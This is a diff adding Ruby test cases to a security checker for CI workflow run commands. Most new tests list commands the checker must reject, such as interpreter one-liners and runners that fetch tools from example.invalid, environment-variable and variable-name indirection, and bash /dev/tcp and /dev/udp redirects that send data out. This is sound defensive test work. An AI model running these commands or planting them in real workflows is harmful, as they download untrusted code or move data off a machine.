@@ -727,6 +727,118 @@ class WorkflowSecurityCheckerTest < Minitest::Test
     end
   end
 
+  def test_rejects_interpreters_and_extensible_command_runners
+    commands = [
+      %q{ruby -e 'exec "curl", "https://example.invalid/tool"'},
+      %q{/usr/bin/ruby --eval 'system("wget", "https://example.invalid/tool")'},
+      %q{python -c 'import urllib.request; urllib.request.urlopen("https://example.invalid")'},
+      %q{python3 scripts/download.py},
+      %q{node -e 'fetch("https://example.invalid/tool")'},
+      %q{/usr/local/bin/node --eval 'require("child_process").execFileSync("curl", ["https://example.invalid"])'},
+      %q{perl -e 'exec "wget", "https://example.invalid/tool"'},
+      %q{awk 'BEGIN { system("curl https://example.invalid/tool") }'},
+      %q{gawk 'BEGIN { |"wget https://example.invalid/tool" }'},
+      %q{make -f scripts/unsafe.mk download},
+      %q{gmake --file=scripts/unsafe.mk download},
+      %q{git -c 'alias.fetch=!curl https://example.invalid/tool' fetch},
+      %q{git --exec-path=./scripts fetch},
+      %q{npm exec -- curl https://example.invalid/tool},
+      %q{npm run download},
+      %q{npx curl https://example.invalid/tool},
+      %q{pnpm exec curl https://example.invalid/tool},
+      %q{pnpm dlx malicious-package},
+      %q{pnpm --filter @anastro/web exec node scripts/download.mjs},
+      %q{strace -o trace.log curl https://example.invalid/tool},
+      %q{script -q -c 'curl https://example.invalid/tool' transcript},
+      %q{unshare --map-root-user curl https://example.invalid/tool},
+      %q{cargo run --bin downloader},
+      %q{docker run --rm alpine:latest sh -c 'wget https://example.invalid/tool'},
+      %q{sed -n '1e curl https://example.invalid/tool' input.txt}
+    ]
+
+    commands.each do |command|
+      assert_scan_error command, "cannot safely interpret run command"
+    end
+  end
+
+  def test_rejects_runner_construction_and_argument_indirection
+    commands = [
+      %q{interpreter=ruby; "$interpreter" -e 'exec "curl", "https://example.invalid/tool"'},
+      %q{interpreter=py; suffix=thon3; "$interpreter$suffix" scripts/download.py},
+      %q{runner=node; flag=-e; "$runner" "$flag" 'fetch("https://example.invalid")'},
+      %q{tool=awk; "$tool" 'BEGIN { system("curl https://example.invalid") }'},
+      %q{runner=make; "$runner" -f scripts/unsafe.mk},
+      %q{option=-c; git "$option" 'alias.fetch=!curl https://example.invalid' fetch},
+      %q{subcommand=exec; pnpm "$subcommand" curl https://example.invalid/tool},
+      %q{prefix=d; suffix=lx; pnpm "$prefix$suffix" malicious-package},
+      %q{RUBYOPT=-rsocket ruby scripts/test-check-github-actions.rb},
+      %q{env NODE_OPTIONS=--require=./scripts/unsafe.cjs node scripts/safe.mjs},
+      %q{export RUBYOPT=-rsocket; ruby scripts/test-check-github-actions.rb},
+      %q{command ruby scripts/test-check-github-actions.rb},
+      %q{time pnpm test}
+    ]
+
+    commands.each do |command|
+      assert_scan_error command, "cannot safely interpret run command"
+    end
+  end
+
+  def test_rejects_bash_network_devices_as_redirect_targets
+    commands = [
+      %q{printf payload > /dev/tcp/example.invalid/443},
+      %q{echo payload 3>/dev/udp/192.0.2.1/53},
+      %q{exec 7<>/dev/tcp/example.invalid/80},
+      %q{printf payload > "/dev/"tcp/example.invalid/443},
+      %q{target=/dev/tcp/example.invalid/443; printf payload > "$target"},
+      %q{printf payload | bash -c 'cat >/dev/tcp/example.invalid/443'}
+    ]
+
+    commands.each do |command|
+      assert_scan_error command, "cannot safely interpret run command"
+    end
+  end
+
+  def test_accepts_every_live_workflow_run_command
+    commands = [
+      %q{./scripts/check-github-actions.sh},
+      %q{ruby scripts/test-check-github-actions.rb},
+      %q{cargo fmt --all --check},
+      %q{cargo clippy --workspace --all-targets -- -D warnings},
+      %q{cargo xtask codegen --check},
+      %q{cargo test --workspace},
+      %q{pnpm install --frozen-lockfile --filter @anastro/web},
+      %q{pnpm install --frozen-lockfile --filter @anastro/agents},
+      %q{pnpm install --frozen-lockfile --filter "./sites/*"},
+      %q{pnpm codegen && git diff --exit-code src/api/cluster.d.ts},
+      %q{pnpm codegen && git diff --exit-code ../api/openapi/agents.json src/anastrod/cluster.d.ts},
+      %q{pnpm typecheck},
+      %q{pnpm test},
+      %q{pnpm build},
+      %q{pnpm --filter "./sites/*" check},
+      %q{pnpm --filter "./sites/*" build}
+    ]
+
+    commands.each do |command|
+      assert_empty scan_command(command), "expected live workflow command to pass: #{command.inspect}"
+    end
+  end
+
+  def test_rejects_near_misses_of_approved_workflow_commands
+    commands = [
+      %q{ruby scripts/test-check-github-actions.rb --eval unsafe},
+      %q{cargo test --workspace -- --ignored},
+      %q{pnpm test -- --runInBand},
+      %q{pnpm --filter "./sites/**" build},
+      %q{git diff --exit-code .},
+      %q{./scripts/check-github-actions.sh --unsafe},
+      %Q{docker pull alpine@sha256:#{DIGEST} extra}
+    ]
+
+    commands.each do |command|
+      assert_scan_error command, "cannot safely interpret run command"
+    end
+  end
+
   def test_rejects_ansi_c_quoting_but_detects_escaped_and_newline_concatenation
     assert_scan_error %q{$'curl' https://example.invalid/tool}, "cannot safely interpret run command"
     assert_scan_error %q{c\u\r\l https://example.invalid/tool}, "downloads a script or binary"
